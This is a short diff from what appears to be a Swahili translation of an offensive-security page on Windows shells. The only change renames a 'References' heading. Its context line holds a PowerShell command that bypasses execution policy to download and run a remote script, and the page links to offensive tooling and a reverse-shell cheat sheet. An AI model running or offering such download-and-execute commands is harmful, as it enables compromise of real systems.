@@ -555,7 +555,7 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
 [WinPWN](https://github.com/SecureThisShit/WinPwn) Konsoli ya PS yenye baadhi ya moduli za PS za offensive na utambuzi wa proxy (IEX).<sup>[[25]](#references)</sup>
 
-## References
+## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
 - [1] [Mwongozo wa Haraka wa Reverse Shell: PHP, ASP, Netcat, Bash na Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
 - [2] [Gists za GitHub za Arno0x](https://gist.github.com/Arno0x)
